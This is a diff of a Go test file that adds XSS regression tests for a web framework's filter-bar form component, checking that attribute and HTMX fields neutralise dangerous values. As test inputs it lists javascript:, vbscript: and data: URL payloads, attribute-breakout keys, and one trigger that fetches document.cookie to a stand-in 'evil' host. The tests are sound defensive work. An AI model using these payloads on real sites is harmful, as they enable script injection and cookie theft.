@@ -25,6 +25,296 @@ import (
 	"github.com/inxpired/hexago-runtime/view/htmltmpl"
 )
 
+// filterbar_test.go — regression guards for the filterbar
+// XSS/sink-parity drain.
+//
+// The theme is mirror-parity: filterbar's writeExtraAttrs and writeBehavior
+// must apply the SAME sanitisers as the hardened htmltmpl reference renderer so
+// a caller cannot smuggle a javascript:/js:-eval payload onto the <form>
+// through the Attrs escape hatch or the typed HTMXBehavior fields, and the
+// typed On map (the only sanctioned hx-on route) is emitted rather than dropped.
+//
+// NEGATIVE-CONTROL: the neutralisation tests FAIL on pre-fix code and PASS with
+// the fix. Must never be deleted or weakened.
+
+// filterBarAttrsHTML renders a FilterBar carrying the supplied Attrs.
+func filterBarAttrsHTML(t *testing.T, attrs map[string]string) string {
+	t.Helper()
+	n := filterbar.FilterBar(filterbar.FilterBarOpts{Action: "/search", Attrs: attrs})
+	rh, ok := n.(view.RawHTML)
+	if !ok {
+		t.Fatalf("FilterBar returned unexpected node type %T", n)
+	}
+	return rh.HTML
+}
+
+// filterBarBehaviorHTML renders a FilterBar carrying the supplied Behavior.
+func filterBarBehaviorHTML(t *testing.T, b view.Behavior) string {
+	t.Helper()
+	n := filterbar.FilterBar(filterbar.FilterBarOpts{Action: "/search", Behavior: b})
+	rh, ok := n.(view.RawHTML)
+	if !ok {
+		t.Fatalf("FilterBar returned unexpected node type %T", n)
+	}
+	return rh.HTML
+}
+
+// =============================================================================
+// URL-bearing Attrs (hx-get/href/…) routed through safeHref
+// =============================================================================
+
+func TestFilterBarAttrsURLBearingSanitised(t *testing.T) {
+	cases := []struct {
+		name string
+		key  string
+		val  string
+	}{
+		{"hx-get javascript:", "hx-get", "javascript:alert(document.cookie)"},
+		{"hx-post javascript:", "hx-post", "javascript:steal()"},
+		{"hx-push-url data:", "hx-push-url", "data:text/html,<script>alert(1)</script>"},
+		{"href javascript:", "href", "javascript:alert(1)"},
+		{"src vbscript:", "src", "vbscript:msgbox(1)"},
+		{"action javascript:", "action", "javascript:alert(1)"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			got := filterBarAttrsHTML(t, map[string]string{tc.key: tc.val})
+			lower := strings.ToLower(got)
+			if strings.Contains(lower, "javascript:") || strings.Contains(lower, "vbscript:") ||
+				strings.Contains(lower, "data:text/html") {
+				t.Errorf("URL-bearing Attrs %q value not sanitised (issue #3244); got: %s", tc.key, got)
+			}
+			if !strings.Contains(got, tc.key+`="#"`) {
+				t.Errorf("URL-bearing Attrs %q not neutralised to # (issue #3244); got: %s", tc.key, got)
+			}
+		})
+	}
+}
+
+// Positive control: a safe URL in a URL-bearing Attrs key passes through.
+func TestFilterBarAttrsURLBearingSafePassthrough(t *testing.T) {
+	got := filterBarAttrsHTML(t, map[string]string{"hx-get": "/list?page=2"})
+	if !strings.Contains(got, `hx-get="/list?page=2"`) {
+		t.Errorf("safe hx-get URL was altered (issue #3244); got: %s", got)
+	}
+}
+
+// =============================================================================
+// formaction / srcdoc name-blocked
+// =============================================================================
+
+func TestFilterBarDangerousAttrNamesDropped(t *testing.T) {
+	cases := []struct {
+		name string
+		key  string
+		val  string
+	}{
+		{"formaction", "formaction", "javascript:alert(1)"},
+		{"FORMACTION uppercase", "FORMACTION", "javascript:alert(1)"},
+		{"srcdoc", "srcdoc", "<script>alert(1)</script>"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			got := filterBarAttrsHTML(t, map[string]string{tc.key: tc.val})
+			lower := strings.ToLower(got)
+			if strings.Contains(lower, strings.ToLower(tc.key)+`=`) {
+				t.Errorf("dangerous attr name %q survived (issue #3245); got: %s", tc.key, got)
+			}
+			if strings.Contains(lower, "javascript:") || strings.Contains(got, "<script>") {
+				t.Errorf("dangerous attr %q payload survived (issue #3245); got: %s", tc.key, got)
+			}
+		})
+	}
+}
+
+// =============================================================================
+// srcset routed through safeSrcset (per-candidate safeHref)
+// =============================================================================
+
+func TestFilterBarAttrsSrcsetSanitised(t *testing.T) {
+	got := filterBarAttrsHTML(t, map[string]string{
+		"srcset": "javascript:alert(1) 1x, https://safe.example/img.jpg 2x",
+	})
+	lower := strings.ToLower(got)
+	if strings.Contains(lower, "javascript:") {
+		t.Errorf("srcset javascript: candidate survived (issue #3247); got: %s", got)
+	}
+	// The safe candidate must survive; the dangerous one is neutralised to #.
+	if !strings.Contains(got, "https://safe.example/img.jpg 2x") {
+		t.Errorf("srcset safe candidate lost (issue #3247); got: %s", got)
+	}
+	if !strings.Contains(got, "# 1x") {
+		t.Errorf("srcset dangerous candidate not neutralised to '# 1x' (issue #3247); got: %s", got)
+	}
+}
+
+// =============================================================================
+// hx-vars name-blocked; hx-request "js:" value-sanitised (Attrs path)
+// =============================================================================
+
+func TestFilterBarHxVarsDropped(t *testing.T) {
+	for _, key := range []string{"hx-vars", "HX-VARS", "data-hx-vars"} {
+		t.Run(key, func(t *testing.T) {
+			got := filterBarAttrsHTML(t, map[string]string{key: "alert(document.cookie)"})
+			if strings.Contains(strings.ToLower(got), "hx-vars") {
+				t.Errorf("hx-vars survived (issue #3226); got: %s", got)
+			}
+			if strings.Contains(got, "alert(") {
+				t.Errorf("hx-vars payload survived (issue #3226); got: %s", got)
+			}
+		})
+	}
+}
+
+func TestFilterBarHxRequestJSPrefixNeutralised(t *testing.T) {
+	got := filterBarAttrsHTML(t, map[string]string{"hx-request": "js:{timeout: steal()}"})
+	if strings.Contains(strings.ToLower(got), "js:") {
+		t.Errorf("hx-request js: prefix survived (issue #3226); got: %s", got)
+	}
+	if !strings.Contains(got, `hx-request="{}"`) {
+		t.Errorf("hx-request not neutralised to {} (issue #3226); got: %s", got)
+	}
+	// Positive control: a plain JSON hx-request config passes through.
+	got2 := filterBarAttrsHTML(t, map[string]string{"hx-request": `{"timeout": 100}`})
+	if !strings.Contains(got2, "100") {
+		t.Errorf("plain JSON hx-request value not preserved (issue #3226); got: %s", got2)
+	}
+}
+
+// =============================================================================
+// BOM / zero-width prefixed "js:" in hx-vals neutralised (Cf strip)
+// =============================================================================
+
+func TestFilterBarHxValsBOMPrefixNeutralised(t *testing.T) {
+	cases := []struct {
+		name string
+		val  string
+	}{
+		{"BOM + js:", "\ufeffjs:alert(1)"},
+		{"ZWSP + js:", "\u200bjs:alert(1)"},
+		{"BOM + javascript:", "\ufeffjavascript:alert(1)"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			got := filterBarAttrsHTML(t, map[string]string{"hx-vals": tc.val})
+			lower := strings.ToLower(got)
+			if strings.Contains(lower, "js:alert") || strings.Contains(lower, "javascript:alert") {
+				t.Errorf("BOM/ZWSP-prefixed js: survived (issue #3295); got: %q", got)
+			}
+			if !strings.Contains(got, "{}") {
+				t.Errorf("BOM/ZWSP-prefixed value not neutralised to {} (issue #3295); got: %q", got)
+			}
+		})
+	}
+}
+
+// =============================================================================
+// typed HTMXBehavior URL fields routed through safeHref
+// =============================================================================
+
+func TestFilterBarBehaviorURLFieldsSanitised(t *testing.T) {
+	cases := []struct {
+		name     string
+		behavior view.HTMXBehavior
+		attr     string
+	}{
+		{"Get", view.HTMXBehavior{Get: "javascript:alert(document.cookie)"}, "hx-get"},
+		{"Post", view.HTMXBehavior{Post: "javascript:steal()"}, "hx-post"},
+		{"Put", view.HTMXBehavior{Put: "javascript:alert(1)"}, "hx-put"},
+		{"Delete", view.HTMXBehavior{Delete: "javascript:alert(1)"}, "hx-delete"},
+		{"PushURL", view.HTMXBehavior{Get: "/x", PushURL: "javascript:alert(1)"}, "hx-push-url"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			got := filterBarBehaviorHTML(t, tc.behavior)
+			if strings.Contains(strings.ToLower(got), "javascript:") {
+				t.Errorf("Behavior.%s javascript: survived (issue #3246); got: %s", tc.name, got)
+			}
+			if !strings.Contains(got, tc.attr+`="#"`) {
+				t.Errorf("Behavior.%s not neutralised to # (issue #3246); got: %s", tc.name, got)
+			}
+		})
+	}
+}
+
+// =============================================================================
+// typed HTMXBehavior.Vals / .Trigger routed through the sanitisers
+// =============================================================================
+
+func TestFilterBarBehaviorValsTriggerSanitised(t *testing.T) {
+	got := filterBarBehaviorHTML(t, view.HTMXBehavior{
+		Get:     "/list",
+		Vals:    "js:{token: document.cookie}",
+		Trigger: "click[fetch('//evil/'+document.cookie)]",
+	})
+	if strings.Contains(strings.ToLower(got), "js:{") {
+		t.Errorf("typed Behavior.Vals js: prefix survived (issue #3251); got: %s", got)
+	}
+	if !strings.Contains(got, `hx-vals="{}"`) {
+		t.Errorf("typed Behavior.Vals not neutralised to {} (issue #3251); got: %s", got)
+	}
+	if strings.Contains(got, "[fetch(") {
+		t.Errorf("typed Behavior.Trigger bracket filter survived (issue #3251); got: %s", got)
+	}
+	if !strings.Contains(got, `hx-trigger="click"`) {
+		t.Errorf("typed Behavior.Trigger event name not preserved (issue #3251); got: %s", got)
+	}
+}
+
+// =============================================================================
+// typed HTMXBehavior.On map emitted as hx-on:<event> (was dropped)
+// =============================================================================
+
+func TestFilterBarBehaviorOnEmitted(t *testing.T) {
+	got := filterBarBehaviorHTML(t, view.HTMXBehavior{
+		Get:    "/search",
+		Target: "#results",
+		On: map[string]string{
+			"htmx:after-request":  "console.log('done')",
+			"htmx:before-request": "spinnerOn()",
+		},
+	})
+	for _, key := range []string{"hx-on:htmx:after-request=", "hx-on:htmx:before-request="} {
+		if !strings.Contains(got, key) {
+			t.Errorf("typed On entry %q was dropped by writeBehavior (issue #3302); got: %s", key, got)
+		}
+	}
+	// The scalar fields still emit alongside On.
+	if !strings.Contains(got, `hx-get="/search"`) || !strings.Contains(got, `hx-target="#results"`) {
+		t.Errorf("scalar Behavior fields lost when On present (issue #3302); got: %s", got)
+	}
+	// Sorted order: after-request precedes before-request.
+	if strings.Index(got, "hx-on:htmx:after-request") >= strings.Index(got, "hx-on:htmx:before-request") {
+		t.Errorf("On entries not emitted in sorted order (issue #3302); got: %s", got)
+	}
+}
+
+// TestFilterBarBehaviorOnOnly confirms IsZero=false when only On is set, so a
+// Behavior with just On entries still emits them (previously fully dropped).
+func TestFilterBarBehaviorOnOnly(t *testing.T) {
+	got := filterBarBehaviorHTML(t, view.HTMXBehavior{
+		On: map[string]string{"click": "doThing()"},
+	})
+	if !strings.Contains(got, `hx-on:click="doThing()"`) {
+		t.Errorf("On-only Behavior did not emit hx-on:click (issue #3302); got: %s", got)
+	}
+}
+
+// =============================================================================
+// Positive control — a safe live-filter Behavior renders byte-stably
+// =============================================================================
+
+func TestFilterBarBehaviorSafePassthrough(t *testing.T) {
+	got := filterBarBehaviorHTML(t, view.HTMXBehavior{
+		Get: "/list", Target: "#results", Trigger: "change", Vals: `{"page": 1}`,
+	})
+	for _, want := range []string{`hx-get="/list"`, `hx-target="#results"`, `hx-trigger="change"`, `hx-vals="{&#34;page&#34;: 1}"`} {
+		if !strings.Contains(got, want) {
+			t.Errorf("safe Behavior field %q not preserved verbatim; got: %s", want, got)
+		}
+	}
+}
+
 // renderFragment renders n inside a view.Fragment and returns the HTML.
 func renderFragment(t *testing.T, n view.Node) string {
 	t.Helper()
@@ -40,7 +330,7 @@ func renderFragment(t *testing.T, n view.Node) string {
 // stickyCSS is the expected sticky CSS string. It must stay byte-identical to
 // the exported filterbar.StickyScopedCSS constant; inlining it here keeps the
 // golden strings self-contained and pins the wire shape independently.
-// #2675: the [data-theme="dark"] rule is included alongside the media query so
+// the [data-theme="dark"] rule is included alongside the media query so
 // the bar stays surface-appropriate when dark mode is driven by the studio's
 // attribute toggle instead of OS preference.
 const stickyCSS = "<style>.filterbar-sticky{position:sticky;top:0;z-index:10;" +
@@ -155,7 +445,7 @@ func TestFilterBar_BasicTextField_WithAction(t *testing.T) {
 }
 
 // TestFilterBar_BehaviorAndAttrs ports the inline "FilterBar with Behavior
-// and Attrs" fixture from view.Fixtures() (#1047 live-filter HTMX wiring).
+// and Attrs" fixture from view.Fixtures() (live-filter HTMX wiring).
 func TestFilterBar_BehaviorAndAttrs(t *testing.T) {
 	node := filterbar.FilterBar(filterbar.FilterBarOpts{
 		Action: "/list",
@@ -174,7 +464,7 @@ func TestFilterBar_BehaviorAndAttrs(t *testing.T) {
 }
 
 // TestFilterBar_Sticky ports the inline "FilterBar sticky self-emits scoped
-// CSS" fixture from view.Fixtures() (#1048).
+// CSS" fixture from view.Fixtures().
 func TestFilterBar_Sticky(t *testing.T) {
 	node := filterbar.FilterBar(filterbar.FilterBarOpts{
 		Action: "/list",
@@ -194,7 +484,7 @@ func TestFilterBar_Sticky(t *testing.T) {
 }
 
 // TestFilterBar_FieldSearch ports the inline "FilterField FieldSearch"
-// fixture from view.Fixtures() (#1045).
+// fixture from view.Fixtures().
 func TestFilterBar_FieldSearch(t *testing.T) {
 	node := filterbar.FilterBar(filterbar.FilterBarOpts{
 		Fields: []filterbar.FilterField{
@@ -210,7 +500,7 @@ func TestFilterBar_FieldSearch(t *testing.T) {
 }
 
 // TestFilterBar_FieldRadio ports the inline "FilterField FieldRadio" fixture
-// from view.Fixtures() (#1045: horizontal radio group with legend).
+// from view.Fixtures() (horizontal radio group with legend).
 func TestFilterBar_FieldRadio(t *testing.T) {
 	node := filterbar.FilterBar(filterbar.FilterBarOpts{
 		Fields: []filterbar.FilterField{
@@ -235,7 +525,7 @@ func TestFilterBar_FieldRadio(t *testing.T) {
 }
 
 // TestFilterBar_FieldRange ports the inline "FilterField FieldRange" fixture
-// from view.Fixtures() (#1045: <input type="range"> with min/max/value).
+// from view.Fixtures() (<input type="range"> with min/max/value).
 func TestFilterBar_FieldRange(t *testing.T) {
 	node := filterbar.FilterBar(filterbar.FilterBarOpts{
 		Fields: []filterbar.FilterField{
@@ -251,7 +541,7 @@ func TestFilterBar_FieldRange(t *testing.T) {
 }
 
 // TestFilterBar_FieldSelectMultiple ports the inline "FilterField FieldSelect
-// multiple" fixture from view.Fixtures() (#1045: multi-select with no placeholder).
+// multiple" fixture from view.Fixtures() (multi-select with no placeholder).
 func TestFilterBar_FieldSelectMultiple(t *testing.T) {
 	node := filterbar.FilterBar(filterbar.FilterBarOpts{
 		Fields: []filterbar.FilterField{
@@ -277,7 +567,7 @@ func TestFilterBar_FieldSelectMultiple(t *testing.T) {
 
 // ─────────────────────────────────────────────────────────────────────────────
 // XSS / security sink tests — ports of the FilterBar cases from
-// htmltmpl/renderer_security_sinks_test.go (#1082, #1086, #1096).
+// htmltmpl/renderer_security_sinks_test.go.
 // ─────────────────────────────────────────────────────────────────────────────
 
 // dangerousSchemes are the payloads that must be neutralised in URL sinks.
@@ -289,7 +579,7 @@ var dangerousSchemes = []string{
 }
 
 // TestFilterBar_ActionXSS_DangerousSchemeNeutralised ports the
-// "FilterBar.Action (#1086)" URL-sink test. Every dangerous-scheme payload
+// "FilterBar.Action" URL-sink test. Every dangerous-scheme payload
 // in Action must be neutralised to "#" by the renderer's safeHref guard.
 func TestFilterBar_ActionXSS_DangerousSchemeNeutralised(t *testing.T) {
 	for _, payload := range dangerousSchemes {
@@ -331,7 +621,7 @@ func TestFilterBar_ActionXSS_LegitimatePassthrough(t *testing.T) {
 }
 
 // attrsBreakoutKeys are hostile Attrs map keys that must be dropped by the
-// renderer's safeAttrName guard (#1082).
+// renderer's safeAttrName guard.
 var attrsBreakoutKeys = []string{
 	`onclick="alert(1)" data-x`,
 	`x" onload="alert(1)`,
@@ -340,7 +630,7 @@ var attrsBreakoutKeys = []string{
 }
 
 // TestFilterBar_AttrsXSS_KeyBreakoutDropped ports the "FilterBar" entry from
-// the attrsSinks table in renderer_security_sinks_test.go (#1082). A hostile
+// the attrsSinks table in renderer_security_sinks_test.go. A hostile
 // Attrs map key carrying a breakout character must be dropped wholesale.
 func TestFilterBar_AttrsXSS_KeyBreakoutDropped(t *testing.T) {
 	for _, key := range attrsBreakoutKeys {
@@ -368,7 +658,7 @@ func TestFilterBar_AttrsXSS_KeyBreakoutDropped(t *testing.T) {
 }
 
 // TestFilterBar_AttrsInlineEventHandlerDropped is the regression guard for
-// issue #2971: FilterBar.Attrs must reject event-handler attribute names
+// FilterBar.Attrs must reject event-handler attribute names
 // (on[a-zA-Z]+, e.g. onclick, onerror) even when those names contain no
 // breakout characters. Before the fix, a key like "onclick" passed the
 // breakout-character check and was emitted verbatim.
@@ -454,7 +744,7 @@ func TestFilterBar_AttrsHxOnDropped(t *testing.T) {
 
 // TestFilterBar_StickyBackground_ExplicitOpaque ports
 // TestFilterBarStickyBackgroundIsExplicitOpaque from
-// renderer_security_sinks_test.go (#1096). The sticky FilterBar's self-emitted
+// renderer_security_sinks_test.go. The sticky FilterBar's self-emitted
 // scoped CSS must not use background:inherit and must emit an explicit
 // opaque token-backed background with a dark-mode override.
 func TestFilterBar_StickyBackground_ExplicitOpaque(t *testing.T) {
@@ -597,7 +887,7 @@ func TestFilterBar_NoFields(t *testing.T) {
 }
 
 // ─────────────────────────────────────────────────────────────────────────────
-// FilterBarCtx — context-aware i18n variant (issue #1918).
+// FilterBarCtx — context-aware i18n variant.
 // ─────────────────────────────────────────────────────────────────────────────
 
 // TestFilterBarCtx_DefaultSubmitFallsBackToEnglish verifies that FilterBarCtx
@@ -751,7 +1041,7 @@ func TestFilterBarCtx_ExplicitSubmitNotOverridden(t *testing.T) {
 
 // TestFilterBarCtx_SelectPlaceholderTranslated verifies that a FieldSelect
 // with an empty Placeholder has its placeholder option text routed through
-// i18n.TC("filterbar.placeholder.all") (issue #1918).
+// i18n.TC("filterbar.placeholder.all").
 func TestFilterBarCtx_SelectPlaceholderTranslated(t *testing.T) {
 	i18n.SetTranslator(func(loc i18n.Locale, key string) string {
 		if loc == "id" && key == "filterbar.placeholder.all" {
@@ -873,11 +1163,11 @@ func TestFilterBarCtx_NilContextSafe(t *testing.T) {
 }
 
 // ─────────────────────────────────────────────────────────────────────────────
-// #2663 — FilterField.Values multi-select sticky state
+// FilterField.Values multi-select sticky state
 // ─────────────────────────────────────────────────────────────────────────────
 
 // TestFilterBar_MultiSelectValues_AllSelectedMarked is the regression backstop
-// for issue #2663: a Multiple FieldSelect with Values set must mark ALL
+// for the multi-value bug: a Multiple FieldSelect with Values set must mark ALL
 // provided values as `selected`, not just the first (or the single Value).
 // Before the fix, only ff.Value (a single string) was compared against each
 // option, so submitting status=a&status=b&status=c and re-rendering with
@@ -975,11 +1265,11 @@ func TestFilterBar_MultiSelectValues_SingleSelectUnaffected(t *testing.T) {
 }
 
 // ─────────────────────────────────────────────────────────────────────────────
-// #2675 — StickyScopedCSS [data-theme="dark"] override
+// StickyScopedCSS [data-theme="dark"] override
 // ─────────────────────────────────────────────────────────────────────────────
 
 // TestFilterBar_StickyScopedCSS_DataThemeDark is the regression backstop for
-// issue #2675: the sticky FilterBar's scoped CSS must declare a
+// the sticky FilterBar's scoped CSS must declare a
 // [data-theme="dark"] override alongside @media(prefers-color-scheme:dark) so
 // the sticky bar stays opaque and surface-appropriate when dark mode is driven
 // by the studio scaffold's data-theme attribute instead of OS preference.
@@ -1004,7 +1294,7 @@ func TestFilterBar_StickyScopedCSS_DataThemeDark(t *testing.T) {
 }
 
 // TestFilterBar_StickyScopedCSS_MediaQueryDarkStillPresent verifies that the
-// @media(prefers-color-scheme:dark) rule is STILL present after the #2675 fix
+// @media(prefers-color-scheme:dark) rule is STILL present after the fix
 // (adding [data-theme="dark"] must not remove the media query — both are needed).
 func TestFilterBar_StickyScopedCSS_MediaQueryDarkStillPresent(t *testing.T) {
 	if !strings.Contains(filterbar.StickyScopedCSS, "prefers-color-scheme:dark") {
@@ -1016,11 +1306,11 @@ func TestFilterBar_StickyScopedCSS_MediaQueryDarkStillPresent(t *testing.T) {
 }
 
 // ─────────────────────────────────────────────────────────────────────────────
-// #2927 — dark-mode regression: FilterBar inputs must carry dark: variants
+// dark-mode regression: FilterBar inputs must carry dark: variants
 // ─────────────────────────────────────────────────────────────────────────────
 
 // TestFilterBar_InputsDarkModeClasses_TextInput is the regression test for
-// issue #2927. The #2665/#2725 dark sweep added dark: Tailwind variants to
+// a dark-mode gap. The dark sweep added dark: Tailwind variants to
 // htmltmpl renderer defaults but missed the filterbar package's own inline
 // constant (defaultFilterBarInputClass). FilterBar emits raw HTML via its own
 // Tier-2 builder; it does NOT route through the renderer, so it must carry
@@ -1041,7 +1331,7 @@ func TestFilterBar_InputsDarkModeClasses_TextInput(t *testing.T) {
 	})
 	got := renderFragment(t, node)
 
-	// The dark border is zinc-400 since #4963 (zinc-600 sat under WCAG 1.4.11's 3:1).
+	// The dark border is zinc-400 (zinc-600 sat under WCAG 1.4.11's 3:1).
 	for _, want := range []string{"dark:bg-zinc-800", "dark:text-zinc-100", "dark:border-zinc-400"} {
 		if !strings.Contains(got, want) {
 			t.Errorf("FieldText input class missing %q — FilterBar inputs must carry dark: variants (#2927)\n got: %s", want, got)
@@ -1068,7 +1358,7 @@ func TestFilterBar_InputsDarkModeClasses_SelectInput(t *testing.T) {
 	})
 	got := renderFragment(t, node)
 
-	// The dark border is zinc-400 since #4963 (zinc-600 sat under WCAG 1.4.11's 3:1).
+	// The dark border is zinc-400 (zinc-600 sat under WCAG 1.4.11's 3:1).
 	for _, want := range []string{"dark:bg-zinc-800", "dark:text-zinc-100", "dark:border-zinc-400"} {
 		if !strings.Contains(got, want) {
 			t.Errorf("FieldSelect class missing %q — FilterBar select must carry dark: variants (#2927)\n got: %s", want, got)
